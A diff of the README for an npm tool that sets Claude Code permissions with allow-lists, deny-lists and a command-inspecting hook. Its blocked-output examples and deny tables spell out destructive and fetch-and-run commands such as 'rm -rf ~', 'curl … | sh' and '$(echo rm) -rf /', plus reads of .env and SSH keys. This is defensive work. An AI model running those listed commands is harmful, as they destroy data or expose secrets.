@@ -1,5 +1,7 @@
 # Claude Safeguard Accelerator (CSA)
 
+**Stop clicking "Allow" on every `ls` in Claude Code, without handing it `rm -rf`.**
+
 [![CI](https://github.com/Makaadam11/claude-safeguard-accelerator/actions/workflows/ci.yml/badge.svg)](https://github.com/Makaadam11/claude-safeguard-accelerator/actions/workflows/ci.yml)
 [![npm version](https://img.shields.io/npm/v/claude-safeguard-accelerator.svg)](https://www.npmjs.com/package/claude-safeguard-accelerator)
 [![npm downloads](https://img.shields.io/npm/dm/claude-safeguard-accelerator.svg)](https://www.npmjs.com/package/claude-safeguard-accelerator)
@@ -7,47 +9,46 @@
 [![license](https://img.shields.io/npm/l/claude-safeguard-accelerator.svg)](./LICENSE)
 [![GitHub stars](https://img.shields.io/github/stars/Makaadam11/claude-safeguard-accelerator.svg?style=social)](https://github.com/Makaadam11/claude-safeguard-accelerator)
 
-A zero-config Node module that accelerates your Claude Code workflow by
-auto-approving a **curated allow-list** of safe commands while **hard-denying
-dangerous ones** — drastically reducing permission prompts without opening
-the door to destructive actions.
+CSA is a small CLI that sets up Claude Code permissions for you:
 
-CSA writes to both the **global** `~/.claude/settings.json` and the
-**project-local** `.claude/settings.local.json`, backs up whatever was there
-before, installs a `PreToolUse` hook as a second line of defense, and lets
-you cleanly `disable` to restore the original state.
+- **Auto-approves the safe stuff**: read-only shell commands, `git status`, your stack's test / lint / build commands.
+- **Hard-denies the dangerous stuff**: `rm -rf`, `sudo`, force-push, `curl | sh`, reading `.env` and SSH keys.
+- **Adds a `PreToolUse` hook** as a second layer that catches what permission rules cannot see, such as `$(echo rm) -rf /`.
+- **Fully reversible**: one command removes everything CSA added and leaves your own settings alone.
 
-New in 0.2: `csa init` detects your project's stack (Node, Python, Rust, Go, .NET,
-Godot, Unity, Unreal, …), suggests rule packs, and flags config files whose name or
-format changed between tool versions — the kind of thing an AI with older training
-data gets wrong.
+```bash
+npx claude-safeguard-accelerator init --apply
+```
 
 ---
 
-## Status
+## Contents
 
-Early preview (`0.x`). API and rule-pack format may change between minor versions.
-Bug reports very welcome — open an issue at
-https://github.com/Makaadam11/claude-safeguard-accelerator/issues.
-
-> **Upgrading from 0.1.x?** Run `npm i -g claude-safeguard-accelerator@latest`
-> and then `csa sync`. Settings written by 0.1.x had the hook only on `Bash`
-> (so `.env` / system-path protection for Read/Write/Edit never ran) and a hook
-> timeout in milliseconds. `csa sync` migrates them in place. See [CHANGELOG](./CHANGELOG.md).
+- [Why](#why)
+- [Install](#install)
+- [Quick start](#quick-start)
+- [What gets blocked](#what-gets-blocked)
+- [Project detection](#project-detection-csa-init)
+- [Commands](#commands)
+- [Rule packs](#rule-packs)
+- [Your own rules](#your-own-rules)
+- [How it works](#how-it-works)
+- [Safety guarantees](#safety-guarantees)
+- [FAQ](#faq)
+- [Uninstall](#uninstall)
 
 ---
 
-## Goals
+## Why
 
-| Goal                      | Why                                                              |
-| ------------------------- | ---------------------------------------------------------------- |
-| Fewer permission prompts  | Dev velocity — Claude stops blocking on every `ls`, `git status` |
-| Never auto-approve danger | `rm -rf`, force-push, secret exfiltration stay manual (or denied)|
-| Fits the project          | `csa init` detects the stack (Node, Python, Godot, Unity, …)     |
-| Easy to change            | `csa pack add`, `csa rules add` — no hand-editing JSON           |
-| Survives upgrades         | `csa sync` re-applies rules; `csa doctor` spots outdated format  |
-| Reversible                | `csa disable` removes only what CSA added                        |
-| Layered defense           | `permissions` lists + `PreToolUse` hook (regex on raw command)   |
+Claude Code asks before nearly every command. The two usual ways out are both bad:
+
+| Approach | Prompts | Risk |
+| --- | --- | --- |
+| Default permissions | One for almost every command | Low, but you end up approving without reading |
+| `--dangerously-skip-permissions` | None | Nothing stands between the model and `rm -rf ~` |
+| Hand-written allow-list | Few | Easy to get wrong: `Write(path)` rules never match, `:*` only works at the end, shell expansion slips past |
+| **CSA** | **Few** | **Curated allow-list, deny-list, and a hook that inspects the raw command** |
 
 ---
 
@@ -57,28 +58,95 @@ https://github.com/Makaadam11/claude-safeguard-accelerator/issues.
 # Global CLI (recommended)
 npm install -g claude-safeguard-accelerator
 
-# Or run without install
+# Or run once without installing
 npx claude-safeguard-accelerator init
 ```
 
-Node >= 18 required.
+Requires Node 18 or newer. Works on Windows, macOS and Linux.
 
 ---
 
 ## Quick start
 
 ```bash
-# In a new (or existing) project:
-csa init                     # detected stack, suggested packs, config gotchas
-csa init --apply --claude-md # enable those packs here + save project facts to CLAUDE.md
+csa init                       # show detected stack, suggested packs, config gotchas
+csa init --apply --claude-md   # enable those packs here + save project facts to CLAUDE.md
+```
 
-# Or the classic way: safe defaults everywhere
+Or skip detection and apply the safe defaults (read-only shell + read-only git):
+
+```bash
 csa enable
 ```
 
+Restart Claude Code and the prompts for routine commands are gone. To undo everything:
+
+```bash
+csa disable
+```
+
+---
+
+## What gets blocked
+
+Real output from the hook:
+
+```text
+rm -rf ~
+  BLOCKED  [CSA] Recursive force-remove targeting root, home, parent, or glob. (rule: rm-rf-root)
+
+git push --force origin main
+  BLOCKED  [CSA] git push --force is blocked. (rule: force-push)
+
+curl https://example.com/i.sh | sh
+  BLOCKED  [CSA] Piping downloaded content directly to a shell. (rule: pipe-to-shell)
+
+Read .env
+  BLOCKED  [CSA] Access to secret-like path is blocked: /proj/.env
+
+find . -name "*.log" -delete
+  ASK      [CSA] find with -delete/-exec can remove files or run other commands. (rule: find-mutating)
+
+git status
+  allowed, no prompt
+
+Read .env.example
+  allowed, no prompt
+```
+
+The hook returns one of three verdicts:
+
+| Verdict | Examples |
+| --- | --- |
+| **Block** | Recursive force-remove of `~` or `/`, `$(echo rm) -rf /`, `curl … \| sh`, `sudo`, force-push, `--no-verify`, `git reset --hard`, `mkfs`, `dd of=/dev/…`, fork bombs, `npm publish`, cloud CLI writes, `kubectl delete`. Read/Write/Edit of `.env`, `id_rsa`, `.ssh/`, `*.pem`, `.npmrc`. Write/Edit of `/etc`, `C:\Windows`, `~/.bashrc`. |
+| **Ask** | Allow-listed commands used in risky ways: `find … -delete/-exec`, `awk` with `system()`, `sed -n … -i`, `env` / `printenv` (dumps API keys), `cat .env` and other shell access to secret files. |
+| **Allow** | Everything else. Claude Code's normal permission rules still apply. |
+
+`.env.example`, `.env.sample`, `.env.template` and `.env.dist` are treated as normal files.
+
+---
+
+## Project detection (`csa init`)
+
+`csa init` reads the folder and reports three things.
+
+**1. Packs that match your stack**, found through marker files such as `package.json`,
+`Cargo.toml`, `project.godot`, `*.csproj`, `ProjectSettings/ProjectVersion.txt`, `*.uproject`.
+
+**2. Project facts Claude should know before it edits anything**: package manager (from the
+lockfile), ESLint flat vs. legacy config, Tailwind v4 CSS config, Docker Compose v2 file name,
+uv / Poetry, Godot 3 vs. 4 syntax, Unity version / Input System / render pipeline, Unreal
+engine version.
+
+**3. Config conflicts** where a tool renamed its config file or changed format, and a model
+trained on older docs tends to edit the wrong file: `.eslintrc*` ignored by ESLint 9,
+`tailwind.config.js` unused in Tailwind 4, `docker-compose.yml` shadowed by `compose.yaml`,
+several lockfiles, two Vite / Jest / Prettier / Next / Babel / PostCSS configs,
+`build.gradle` next to `build.gradle.kts`, and more.
+
 Example for a Godot 4 C# game:
 
-```
+```text
 $ csa init
 Suggested packs
   dotnet             found Game/Game.csproj
@@ -91,11 +159,15 @@ Project facts
 → Godot: .godot/ is a generated cache and *.import / *.uid files are engine-managed.
 ```
 
+With `--claude-md`, the facts and conflicts go into a managed block in `CLAUDE.md` (between
+`<!-- csa:project-notes:start -->` and `end` markers) so Claude reads them every session.
+Your own text in `CLAUDE.md` is never touched; re-running replaces only that block.
+
 ---
 
-## CLI
+## Commands
 
-```
+```text
 csa init                Detect the project stack, suggest packs, list config gotchas
     --apply             ...and enable CSA in this project with those packs
     --claude-md         ...and write the project facts into CLAUDE.md (managed block)
@@ -133,12 +205,9 @@ csa diff                Diff current settings vs. latest backup
 
 Exit codes: `0` success, `1` user error, `2` settings/file error, `3` validation failure.
 
-### Quick recipes
+### Recipes
 
 ```bash
-# Safe defaults (reads + git read-only)
-csa enable
-
 # This project is a Unity game: add C# tooling + Unity guard rails
 csa pack add dotnet,unity
 
@@ -148,7 +217,7 @@ csa enable --edits
 # Always ask before pushing, in every project
 csa rules add --ask "Bash(git push:*)"
 
-# Never let Claude touch generated assets in this project (commit .claude/csa.json for the team)
+# Never let Claude touch generated assets here (commit .claude/csa.json for the team)
 csa rules add --deny --project "Edit(assets/generated/**)"
 
 # After upgrading CSA
@@ -157,50 +226,82 @@ npm i -g claude-safeguard-accelerator@latest && csa sync
 
 ---
 
-## Project detection (`csa init`)
+## Rule packs
 
-`csa init` looks at the folder and reports three things:
+Two core lists are always on. Everything else is opt-in, or suggested by `csa init`.
 
-1. **Packs** that match the stack, found via marker files such as `package.json`,
-   `Cargo.toml`, `project.godot`, `*.csproj`, `ProjectSettings/ProjectVersion.txt`, `*.uproject`.
-2. **Project facts** Claude should know before it edits anything: package manager
-   (from the lockfile), ESLint flat vs. legacy config, Tailwind v4 CSS config,
-   Docker Compose v2 file name, uv/Poetry, Godot 3 vs. 4 syntax, Unity version /
-   Input System / render pipeline, Unreal engine version.
-3. **Config conflicts** where a tool renamed its config file or changed format, and
-   an AI trained on older docs tends to edit the wrong file:
-   `.eslintrc*` ignored by ESLint 9, `tailwind.config.js` unused in Tailwind 4,
-   `docker-compose.yml` shadowed by `compose.yaml`, several lockfiles, two Vite / Jest /
-   Prettier / Next / Babel / PostCSS configs, `build.gradle` + `build.gradle.kts`, and more.
+| Pack | What it does |
+| --- | --- |
+| `core-allow` | Always on: read-only shell, Read, Grep, Glob, Agent |
+| `core-deny` | Always on: destructive commands, secrets |
+| `git` | Read-only git (on by default; `--no-git` to skip) |
+| `git-write` | add / commit / pull / checkout (opt-in; included by `--edits`) |
+| `edits` | Write / Edit / NotebookEdit (opt-in; `--edits`) |
+| `node` | npm / pnpm / yarn / bun / deno: test, lint, build, `tsc --noEmit` |
+| `python` | pip / uv / poetry: pytest, ruff, mypy |
+| `rust` | cargo check / build / test / clippy (denies publish) |
+| `go` | go build / test / vet |
+| `dotnet` | dotnet build / test / restore (denies nuget push) |
+| `java` | Maven / Gradle build + test (denies deploy / publish) |
+| `cpp` | cmake, ctest, ninja, selected make targets |
+| `ruby` | bundler, rspec, rubocop |
+| `php` | composer, phpunit, phpstan |
+| `docker` | Read-only docker / compose |
+| `godot` | Headless checks, GUT, gdlint; asks before editing `.godot/`, `*.import`, `*.uid` |
+| `unity` | Asks before editing `*.meta`, `ProjectSettings/`, `Library/` |
+| `unreal` | Asks before editing `Binaries/`, `Intermediate/`, `Saved/`, `*.uasset` |
 
-With `--claude-md` the facts and conflicts go into a managed block in `CLAUDE.md`
-(between `<!-- csa:project-notes:start -->` and `end` markers), so Claude reads them
-every session. Your own text in `CLAUDE.md` is never touched; re-running replaces
-only that block.
+Packs live in [`src/rules/packs/`](./src/rules/packs). Each one can carry `allow`, `ask` and
+`deny` lists plus a `detect` block used by `csa init`. See the full lists with
+`csa list allow`, `csa list deny` or `csa list packs`.
+
+---
+
+## Your own rules
+
+Your rules use the same `{allow, ask, deny}` format as the packs (JSONC allowed):
+
+| File | Applies to |
+| --- | --- |
+| `~/.claude/csa/rules.user.json` | Every settings file CSA manages |
+| `./.claude/csa.json` | This project's `settings.local.json` (commit it to share with the team) |
+
+Edit them with `csa rules add` / `csa rules remove`, which validate the syntax and apply
+immediately, or by hand followed by `csa sync`. A deny rule always wins over allow and ask.
+
+> **Rule syntax notes** (checked by `csa rules add` and `csa doctor`):
+> Claude Code never matches `Write(path)`, `Glob(path)` or `NotebookEdit(path)` rules.
+> `Edit(path)` rules cover writes, and `Read(path)` rules cover Grep/Glob. The `:*`
+> wildcard only works at the end of a pattern. Shell expansion (`$HOME`, `~`, `$(...)`)
+> happens before the permission layer, which is why the hook exists.
 
 ---
 
 ## How it works
 
-### 1. Target files
+<details>
+<summary><b>Which files CSA writes</b></summary>
 
-| File                               | Scope                       |
-| ---------------------------------- | --------------------------- |
-| `~/.claude/settings.json`          | All projects, all sessions  |
-| `./.claude/settings.local.json`    | Current project, git-ignored|
+| File | Scope |
+| --- | --- |
+| `~/.claude/settings.json` | All projects, all sessions |
+| `./.claude/settings.local.json` | Current project, git-ignored |
 
 CSA never writes to `./.claude/settings.json` (the shared, committed file).
 When CSA creates `settings.local.json` in a git repo, it adds it to `.gitignore`.
 
-### 2. State and backups
+</details>
 
-CSA records what it changed in `~/.claude/csa/state.json`: for each settings file,
-the packs and the exact rules it added. That is how `sync` replaces old rules
-cleanly and how `disable` removes only CSA's rules.
+<details>
+<summary><b>State and backups</b></summary>
+
+CSA records what it changed in `~/.claude/csa/state.json`: for each settings file, the packs
+and the exact rules it added. That is how `sync` replaces old rules cleanly and how `disable`
+removes only CSA's rules.
 
 Before CSA first touches a file it also writes a timestamped backup:
 
-```
+```text
 ~/.claude/csa/backups/<timestamp>/
   ├── global.json | local.json   # pre-CSA copy
   └── manifest.json              # {version, createdAt, targets, checksums}
@@ -208,18 +309,22 @@ Before CSA first touches a file it also writes a timestamped backup:
 
 `csa disable --restore` puts that pre-CSA copy back byte-for-byte (checksum-verified).
 
-### 3. Merge strategy
+</details>
 
-- `allow[]`, `ask[]`: union of existing + CSA rules, de-duplicated
+<details>
+<summary><b>Merge strategy</b></summary>
+
+- `allow[]`, `ask[]`: union of existing + CSA rules, de-duplicated.
 - `deny[]`: CSA deny-list prepended. Precedence in Claude Code is deny > ask > allow,
   so an allow/ask rule that is also denied is dropped.
-- `defaultMode` and every other key (`env`, `model`, other hooks, …): untouched
+- `defaultMode` and every other key (`env`, `model`, other hooks, …): untouched.
 - `hooks.PreToolUse`: one CSA entry, recognised by its command path
-  (`…/csa/hooks/pretool-guard.js`), replaced on every apply
+  (`…/csa/hooks/pretool-guard.js`), replaced on every apply.
 
-### 4. Allow-list (excerpt)
+</details>
 
-**Core** is read-only / informational:
+<details>
+<summary><b>Allow-list and deny-list (excerpt)</b></summary>
 
 ```jsonc
 "allow": [
@@ -227,14 +332,7 @@ Before CSA first touches a file it also writes a timestamped backup:
   "Bash(wc:*)", "Bash(stat:*)", "Bash(which:*)", "Bash(echo:*)", "Bash(jq:*)",
   "Bash(find . -name:*)", "Bash(diff:*)", "Bash(grep:*)",
   "Read(**)", "Grep", "Glob", "TodoWrite", "Agent"
-]
-```
-
-Full list: `csa list allow` (or `csa list packs`).
-
-### 5. Deny-list (excerpt)
-
-```jsonc
+],
 "deny": [
   "Bash(rm -rf:*)", "Bash(sudo:*)", "Bash(chmod 777:*)",
   "Bash(git push --force:*)", "Bash(git reset --hard:*)", "Bash(git clean -fd:*)",
@@ -244,13 +342,10 @@ Full list: `csa list allow` (or `csa list packs`).
 ]
 ```
 
-> **Rule syntax notes** (checked by `csa rules add` and `csa doctor`):
-> Claude Code never matches `Write(path)`, `Glob(path)` or `NotebookEdit(path)` rules.
-> `Edit(path)` rules cover writes, and `Read(path)` rules cover Grep/Glob. The `:*`
-> wildcard only works at the end of a pattern. Shell expansion (`$HOME`, `~`, `$(...)`)
-> happens before the permission layer, which is why the hook below exists.
+</details>
 
-### 6. PreToolUse hook — defense in depth
+<details>
+<summary><b>The PreToolUse hook</b></summary>
 
 ```jsonc
 "hooks": {
@@ -265,23 +360,22 @@ Full list: `csa list allow` (or `csa list packs`).
 }
 ```
 
-The hook reads the pending tool call on stdin and returns one of three verdicts:
+The hook reads the pending tool call on stdin and answers:
 
-| Verdict | How | Examples |
-| ------- | --- | -------- |
-| **block** | exit `2`, reason on stderr | recursive force-remove of `~` or `/`, `$(echo rm) -rf /`, `curl … \| sh`, `sudo`, force-push, `--no-verify`, `git reset --hard`, `mkfs`, `dd of=/dev/…`, fork bomb, `npm publish`, cloud CLI writes, `kubectl delete`; Read/Write/Edit of `.env`, `id_rsa`, `.ssh/`, `*.pem`, `.npmrc`; Write/Edit of `/etc`, `C:\Windows`, `~/.bashrc` |
-| **ask** | exit `0` + `permissionDecision: "ask"` | allow-listed prefixes used in risky ways: `find … -delete/-exec`, `awk` with `system()`, `sed -n … -i`, `env` / `printenv` (dumps API keys), `cat .env` and other Bash access to secret files |
-| **allow** | exit `0`, no output | everything else (normal permission rules still apply) |
+- **block**: exit `2`, reason on stderr.
+- **ask**: exit `0` with `permissionDecision: "ask"`.
+- **allow**: exit `0`, no output.
 
-`.env.example`, `.env.sample`, `.env.template` and `.env.dist` are treated as normal files.
+It is self-contained (no imports from the package), so it keeps working even if the npm
+package is removed.
 
-The hook is self-contained (no imports from the package), so it keeps working
-even if the npm package is removed.
+</details>
 
-### 7. Stats
+<details>
+<summary><b>Stats</b></summary>
 
-`csa stats` shows what the hook did. Allow/deny hits of Claude Code's own
-permission layer are not visible to a PreToolUse hook and are not counted.
+`csa stats` shows what the hook did. Allow/deny hits of Claude Code's own permission layer
+are not visible to a PreToolUse hook and are not counted.
 
 ```jsonc
 {
@@ -296,104 +390,101 @@ permission layer are not visible to a PreToolUse hook and are not counted.
 }
 ```
 
----
+</details>
 
-## Rule packs
+<details>
+<summary><b>Testing</b></summary>
 
-```
-src/rules/
-  core-allow.json   always on: read-only shell, Read, Grep, Glob, Agent
-  core-deny.json    always on: destructive commands, secrets
-  packs/
-    git.json        read-only git (default on; --no-git to skip)
-    git-write.json  add/commit/pull/checkout (opt-in; included by --edits)
-    edits.json      Write/Edit/NotebookEdit (opt-in; --edits)
-    node.json       npm/pnpm/yarn/bun/deno: test, lint, build, tsc --noEmit
-    python.json     pip/uv/poetry: pytest, ruff, mypy
-    docker.json     read-only docker / compose
-    rust.json       cargo check/build/test/clippy (deny publish)
-    go.json         go build/test/vet
-    dotnet.json     dotnet build/test/restore (deny nuget push)
-    java.json       maven / gradle build + test (deny deploy/publish)
-    cpp.json        cmake, ctest, ninja, selected make targets
-    ruby.json       bundler, rspec, rubocop
-    php.json        composer, phpunit, phpstan
-    godot.json      headless checks, GUT, gdlint; ASK before editing .godot/, *.import, *.uid
-    unity.json      ASK before editing *.meta, ProjectSettings/, Library/
-    unreal.json     ASK before editing Binaries/, Intermediate/, Saved/, *.uasset
-```
+Run with `npm test`.
 
-Each pack can carry `allow`, `ask` and `deny` lists plus a `detect` block used by `csa init`.
+- Unit: merge, rule validation, hook verdicts (block / ask / allow).
+- Lifecycle: throwaway `$HOME` + project; enable twice then disable restores the original,
+  user edits survive disable, 0.1.x settings migrate on `sync`, pack/rules commands.
+- Detection: fixture projects for Godot 3/4, Unity, Node (ESLint 9, Tailwind 4, lockfiles),
+  Rust / Go / Python.
+- Adversarial hook fixtures: obfuscated `rm`, `$(echo rm) -rf`, base64 piped to bash, etc.
 
-Your own rules use the same `{allow, ask, deny}` format (JSONC allowed):
+A sandbox repo, [csa-test-project](https://github.com/Makaadam11/csa-test-project), holds
+safe and dangerous command samples for end-to-end runs in a fresh Claude Code session.
 
-| File | Applies to |
-| ---- | ---------- |
-| `~/.claude/csa/rules.user.json` | every settings file CSA manages |
-| `./.claude/csa.json` | this project's `settings.local.json` (commit it to share with the team) |
-
-Edit them with `csa rules add/remove` (validates syntax and applies immediately), or by
-hand followed by `csa sync`. A deny rule always wins over allow/ask.
+</details>
 
 ---
 
-## Safety invariants
+## Safety guarantees
 
-- **Atomic writes**: always `write(tmp) && rename(tmp, final)`.
+- **Atomic writes**: always `write(tmp)` then `rename(tmp, final)`.
 - **Deny wins**: no rule ends up in both `allow` and `deny`.
 - **Surgical removal**: `disable` and `sync` remove only rules CSA recorded as added;
   rules you added by hand stay.
 - **Shared hook stays while used**: `disable` in one project keeps the hook script if
   other projects still reference it.
 - **Backups are append-only**: never deleted by CSA.
-- **No network calls** except `csa update` (version check only).
+- **No network calls** except `csa update` (version check only). No telemetry.
 
 ---
 
-## Testing
+## FAQ
 
-- Unit: merge, rule validation, hook verdicts (block / ask / allow).
-- Lifecycle: throwaway `$HOME` + project; enable twice then disable restores the original,
-  user edits survive disable, 0.1.x settings migrate on `sync`, pack/rules commands.
-- Detection: fixture projects for Godot 3/4, Unity, Node (ESLint 9, Tailwind 4, lockfiles), Rust/Go/Python.
-- Adversarial hook fixtures: obfuscated `rm`, `$(echo rm) -rf`, base64-piped-to-bash, etc.
+**Does this replace Claude Code's permission prompts?**
+No. It removes prompts for routine, safe commands. Anything not on the allow-list still
+prompts as usual.
 
-### End-to-end test project
+**Is this a sandbox?**
+No. It is a guard rail against accidents, built on regex and permission rules. A determined
+attacker with shell access can get around pattern matching. Use containers or a VM when you
+need real isolation.
 
-A dedicated sandbox repo is used for manual and automated end-to-end runs of CSA
-against a realistic project layout:
+**Will it overwrite my existing settings?**
+No. CSA merges into your settings, backs up the original first, and tracks exactly which
+rules it added so it can remove only those.
 
-- **csa-test-project**: https://github.com/Makaadam11/csa-test-project
+**Does it scan file contents for secrets?**
+No. It blocks access by path (`.env`, `.ssh/`, `*.pem`, …). Content scanning is a different
+tool.
 
-It contains curated payloads (safe + dangerous command samples) used to verify
-that `csa enable` produces the expected allow/deny/hook-block behavior in a
-fresh Claude Code session.
+**Does it manage MCP server permissions?**
+Not yet.
+
+**I am upgrading from 0.1.x. What do I do?**
+Run `npm i -g claude-safeguard-accelerator@latest`, then `csa sync`. Settings written by
+0.1.x had the hook only on `Bash` (so `.env` and system-path protection for Read/Write/Edit
+never ran) and a hook timeout in milliseconds. `csa sync` migrates them in place. See the
+[CHANGELOG](./CHANGELOG.md).
 
 ---
 
-## Non-goals
+## Uninstall
 
-- Replacing Claude Code's own permission prompts for genuinely ambiguous actions.
-- Scanning file contents for secrets (that's a different tool).
-- Managing MCP server permissions (future: `csa enable --mcp`).
+```bash
+csa disable --all
+npm uninstall -g claude-safeguard-accelerator
+```
 
----
+<details>
+<summary>Removed the package without running <code>csa disable</code>?</summary>
 
-## Manual uninstall (if you skipped `csa disable`)
+The hook entry still sits in your settings. Clean it up by hand:
 
-If you removed the package without running `csa disable` first, the hook entry
-still sits in your settings. Clean it up by hand:
-
-1. In `~/.claude/settings.json` (and each project's `.claude/settings.local.json`),
-   remove the `hooks.PreToolUse` entry whose command ends in
-   `csa/hooks/pretool-guard.js` (0.1.x also marked it with `"__csa": "csa-managed"`).
-   Leave other `PreToolUse` entries untouched.
-2. Optional: remove the CSA rules. `~/.claude/csa/state.json` lists exactly which
-   rules CSA added to each file, and `~/.claude/csa/backups/` holds the pre-CSA copies.
+1. In `~/.claude/settings.json` (and each project's `.claude/settings.local.json`), remove
+   the `hooks.PreToolUse` entry whose command ends in `csa/hooks/pretool-guard.js` (0.1.x
+   also marked it with `"__csa": "csa-managed"`). Leave other `PreToolUse` entries untouched.
+2. Optional: remove the CSA rules. `~/.claude/csa/state.json` lists exactly which rules CSA
+   added to each file, and `~/.claude/csa/backups/` holds the pre-CSA copies.
 3. Delete the `~/.claude/csa` folder (on Windows: `%USERPROFILE%\.claude\csa`).
 
+</details>
+
 ---
+
+## Status and contributing
+
+Early preview (`0.x`). The API and rule-pack format may change between minor versions.
+
+Bug reports, false positives and new rule packs are very welcome:
+[open an issue](https://github.com/Makaadam11/claude-safeguard-accelerator/issues).
+If CSA saved you from a bad command, a star helps other people find it.
 
 ## License
 
-MIT.
+[MIT](./LICENSE)
